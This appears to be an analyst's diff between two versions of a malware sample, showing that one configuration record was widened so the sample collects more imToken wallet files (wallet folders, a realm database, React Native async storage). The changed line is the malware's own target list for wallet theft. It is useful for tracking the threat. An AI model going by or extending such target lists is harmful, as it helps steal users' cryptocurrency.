@@ -1,0 +1,11 @@
+Semantic diff of 0/pe_worker.js -> 2/samples/pe_worker_2026-12-23.js
+(escaped newline sequences normalized for readability; only changed records shown)
+
+Only the imToken record in WAR_SANDBOX_SPECS differs. The sample's separate
+WALLET_BUNDLE_IDS map already had broader imToken paths in both versions; this
+change extends the WAR sandbox collection routine to cover more of the same
+target data (Documents/wallets, default.realm and React Native async storage).
+
+@@ replace old escaped-lines 10312-10313 new 10312-10313 @@
+- \t{ cmd: \"sb_imtoken\", key: \"imtoken\", ids: [\"im.token.app\"], files: [\"Documents/walletsV2/*\"] },
++ \t{ cmd: \"sb_imtoken\", key: \"imtoken\", ids: [\"im.token.app\"], files: [\"Documents/walletsV2/*\", \"Documents/wallets/*\", \"Documents/default.realm\", \"Documents/RCTAsyncLocalStorage_V1/*\", \"Library/Application Support/im.token.app/RCTAsyncLocalStorage_V1/*\"] },
